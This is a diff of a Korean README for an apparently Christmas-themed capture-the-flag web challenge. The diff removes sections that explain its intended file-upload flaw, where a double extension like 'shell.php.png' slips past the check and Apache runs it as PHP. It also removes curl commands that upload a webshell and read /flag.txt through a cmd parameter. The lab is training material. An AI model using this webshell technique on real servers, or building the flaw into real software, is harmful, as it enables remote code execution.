@@ -31,29 +31,6 @@ docker compose down
 
 ---
 
-## 🚩 플래그 변경
-
-플래그는 컨테이너 시작 시 `entrypoint.sh` 가 `FLAG` 환경변수를 읽어
-웹 루트 바깥인 `/flag.txt` 에 기록합니다. 웹에서는 직접 접근할 수 없고,
-**웹쉘 RCE 로 명령을 실행해야만** 읽을 수 있습니다.
-
-`docker-compose.yml` 에서 값을 바꾸면 됩니다:
-
-```yaml
-    environment:
-      FLAG: "xmas{여기에_원하는_플래그}"
-```
-
-변경 후 다시 띄우기:
-
-```bash
-docker compose up -d --force-recreate
-```
-
-형식: `xmas{...}`
-
----
-
 ## 🧩 동작 개요
 
 | 경로 | 설명 |
@@ -65,28 +42,3 @@ docker compose up -d --force-recreate
 | `/flag.txt`    | 플래그 (웹 루트 바깥, RCE 로만 획득) |
 
 ---
-
-## 🔧 취약점 설계 요약 (상세는 `solution.md`)
-
-1. `upload.php` 가 `pathinfo(PATHINFO_EXTENSION)` 으로 **마지막 확장자만** 검사 → `shell.php.png` 통과.
-2. `apache/xmas-album.conf` 의 `AddHandler application/x-httpd-php .php` 가
-   파일명 **어디에든** `.php` 가 있으면 PHP 로 실행 → `shell.php.png` 실행됨.
-3. 업로드 디렉토리가 웹 접근 + PHP 실행 가능 → 웹쉘 트리거.
-
-소스 유출 방지(`.git`, `*.bak`, `*~`, `*.swp` 차단)는 적용했지만,
-**의도된 취약점은 그대로 동작**합니다.
-
----
-
-## ✅ 동작 검증 (요약)
-
-```bash
-# 1) 웹쉘 업로드
-curl -s -F 'photo=@shell.php.png' http://localhost:8003/upload.php
-
-# 2) RCE 로 플래그 읽기
-curl -s 'http://localhost:8003/uploads/shell.php.png?cmd=cat%20/flag.txt'
-# -> xmas{...}
-```
-
-자세한 단계별 익스플로잇은 `solution.md` 참고.
